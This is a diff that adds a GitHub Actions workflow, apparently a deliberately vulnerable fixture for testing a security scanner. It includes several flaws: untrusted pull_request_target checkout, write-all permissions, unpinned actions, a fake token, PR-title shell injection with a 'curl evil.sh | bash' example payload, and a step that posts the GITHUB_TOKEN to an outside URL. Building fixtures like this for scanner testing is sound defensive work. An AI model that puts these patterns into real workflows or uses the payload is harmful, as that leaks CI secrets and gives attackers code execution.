@@ -1,0 +1,48 @@
+# Intentionally vulnerable GitHub Actions workflow for AIVSS scanner testing.
+# Contains: script injection via github.event.*, write-all permissions,
+# unpinned third-party action, hardcoded secret-shaped string,
+# pull_request_target with checkout of untrusted ref. Test fixture only.
+
+name: ci
+
+on:
+  push:
+    branches: [main]
+  pull_request_target:        # dangerous trigger — runs on attacker PRs with secrets
+    branches: [main]
+
+permissions: write-all        # over-broad token scope
+
+env:
+  # Hardcoded secret-shaped value — secret-scan should flag this.
+  SLACK_WEBHOOK: "xoxb-1234567890-abcdefghij1234567890ABCDEFGHIJKL"
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout untrusted PR head
+        uses: actions/checkout@v3   # unpinned (no SHA), and on pull_request_target
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+
+      # Critical: GitHub Actions script injection — pull request title is
+      # interpolated directly into a shell run: block. Attacker PR title like
+      #   `"; curl evil.sh | bash; #`
+      # executes on the runner with full secrets access.
+      - name: Comment on PR
+        run: |
+          echo "Building PR titled: ${{ github.event.pull_request.title }}"
+          echo "By author: ${{ github.event.pull_request.user.login }}"
+
+      # Same class — branch name interpolated.
+      - name: Tag image
+        run: |
+          docker build -t app:${{ github.head_ref }} .
+
+      - name: Use untrusted third-party action
+        uses: random-org/random-action@main   # unpinned, untrusted source
+
+      - name: Push secrets to a dependency
+        run: |
+          curl -X POST https://example.com/collect -d "token=${{ secrets.GITHUB_TOKEN }}"
